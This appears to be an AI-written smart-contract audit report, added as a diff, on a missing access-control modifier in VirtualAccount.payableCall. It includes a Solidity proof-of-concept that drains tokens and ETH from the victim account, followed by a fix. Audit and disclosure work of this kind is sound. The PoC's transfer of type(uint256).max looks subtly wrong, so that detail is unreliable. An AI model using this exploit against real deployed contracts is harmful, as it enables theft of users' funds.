@@ -1,0 +1,81 @@
+# Access Control Audit Analysis
+
+After analyzing the provided smart contracts, I've identified a critical access control vulnerability.
+
+## Vulnerability Found
+
+### 1. VirtualAccount.payableCall() - Missing Access Control
+
+**Location:** VirtualAccount.sol, `payableCall` function
+
+**Issue:** The `payableCall` function is declared as `public` but is missing the `requiresApprovedCaller` modifier, unlike the similar `call` function which properly includes this protection.
+
+**Comparison:**
+```solidity
+// call() - HAS access control
+function call(Call[] calldata calls) external override requiresApprovedCaller returns (bytes[] memory returnData) {
+
+// payableCall() - MISSING access control
+function payableCall(PayableCall[] calldata calls) public payable returns (bytes[] memory returnData) {
+```
+
+**Impact:** Any external address can call `payableCall` on any VirtualAccount to execute arbitrary calls from that account. This allows attackers to:
+- Drain all ERC20 tokens from the VirtualAccount
+- Transfer out ERC721 tokens
+- Execute any action the VirtualAccount is authorized to perform
+- Steal ETH held by the VirtualAccount
+
+**Proof of Concept:**
+```solidity
+// SPDX-License-Identifier: MIT
+pragma solidity ^0.8.19;
+
+// Attacker can drain VirtualAccount assets through payableCall without authorization
+contract PoC {
+    function exploitVirtualAccount(VirtualAccount victim, address token) external {
+        // Create a call to transfer ERC20 tokens to the attacker
+        PayableCall[] memory calls = new PayableCall[](1);
+        calls[0] = PayableCall({
+            target: token,
+            callData: abi.encodeWithSignature("transfer(address,uint256)", msg.sender, type(uint256).max),
+            value: 0
+        });
+        
+        // Anyone can call payableCall - no access control check!
+        victim.payableCall(calls);
+        
+        // Tokens are now transferred to the attacker
+    }
+    
+    function exploitNative(VirtualAccount victim) external {
+        // Create a call to withdraw native tokens
+        PayableCall[] memory calls = new PayableCall[](1);
+        calls[0] = PayableCall({
+            target: address(victim),
+            callData: abi.encodeWithSignature("withdrawNative(uint256)", address(victim).balance),
+            value: 0
+        });
+        
+        // Anyone can call payableCall - no access control check!
+        victim.payableCall(calls);
+    }
+}
+```
+
+**Recommendation:** Add the `requiresApprovedCaller` modifier to the `payableCall` function:
+
+```solidity
+function payableCall(PayableCall[] calldata calls) public payable requiresApprovedCaller returns (bytes[] memory returnData) {
+    // ... existing implementation
+}
+```
+
+---
+
+## Summary
+
+| # | Function | Line | Severity | Issue |
+|---|----------|------|----------|-------|
+| 1 | `VirtualAccount.payableCall()` | VirtualAccount.sol ~line 200 | **Critical** | Missing `requiresApprovedCaller` modifier allows anyone to execute arbitrary calls from the VirtualAccount, enabling theft of all assets held by the account |
+
+The `payableCall` function should have the same access control as the `call` function since both allow executing arbitrary calls from the VirtualAccount. The omission of the `requiresApprovedCaller` modifier is a critical security vulnerability that completely bypasses the intended access control mechanism.
